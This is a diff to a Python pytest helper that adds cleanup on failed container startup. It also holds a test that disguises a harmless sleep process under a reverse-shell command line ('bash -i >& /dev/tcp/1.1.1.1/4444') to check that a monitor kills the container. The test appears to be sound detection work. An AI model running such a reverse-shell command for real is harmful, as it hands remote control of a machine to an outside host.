@@ -586,13 +586,15 @@ def start_shell(test_workspace, coi_binary, slot, extra_args=()):
     container_name = (
         get_container_name_from_workspace(test_workspace).rsplit("-", 1)[0] + f"-{slot}"
     )
-    if not wait_for_container_running(container_name):
-        # The shell is ours to reap even when the container never starts:
-        # pytest.fail propagates and the caller never sees proc.
+    try:
+        if not wait_for_container_running(container_name):
+            pytest.fail(f"Container {container_name} did not start")
+        # Let the monitoring baseline stabilize before injecting.
+        time.sleep(10)
+    except BaseException:
+        # The caller never sees proc when the start fails.
         reap_process(proc)
-        pytest.fail(f"Container {container_name} did not start")
-    # Let the monitoring baseline stabilize before injecting.
-    time.sleep(10)
+        raise
     return container_name, proc
 
 
@@ -637,32 +639,34 @@ def trigger_critical_and_wait_kill(coi_binary, test_workspace, slot, kill_timeou
     container_name = (
         get_container_name_from_workspace(test_workspace).rsplit("-", 1)[0] + f"-{slot}"
     )
-    if not wait_for_container_running(container_name):
-        # The shell is ours to reap even when the container never starts:
-        # pytest.fail propagates and the caller never sees proc.
+    try:
+        if not wait_for_container_running(container_name):
+            pytest.fail(f"Container {container_name} did not start")
+        time.sleep(10)  # let the monitoring baseline stabilize
+        subprocess.Popen(
+            [
+                "incus",
+                "exec",
+                container_name,
+                "--",
+                "bash",
+                "-c",
+                "exec -a 'bash -i >& /dev/tcp/1.1.1.1/4444' sleep 30",
+            ],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        time.sleep(5)
+        killed = False
+        for _ in range(kill_timeout):
+            time.sleep(1)
+            if container_absent(container_name):
+                killed = True
+                break
+    except BaseException:
+        # The caller never sees proc when the start fails.
         reap_process(proc)
-        pytest.fail(f"Container {container_name} did not start")
-    time.sleep(10)  # let the monitoring baseline stabilize
-    subprocess.Popen(
-        [
-            "incus",
-            "exec",
-            container_name,
-            "--",
-            "bash",
-            "-c",
-            "exec -a 'bash -i >& /dev/tcp/1.1.1.1/4444' sleep 30",
-        ],
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-    )
-    time.sleep(5)
-    killed = False
-    for _ in range(kill_timeout):
-        time.sleep(1)
-        if container_absent(container_name):
-            killed = True
-            break
+        raise
     return proc, container_name, killed
 
 
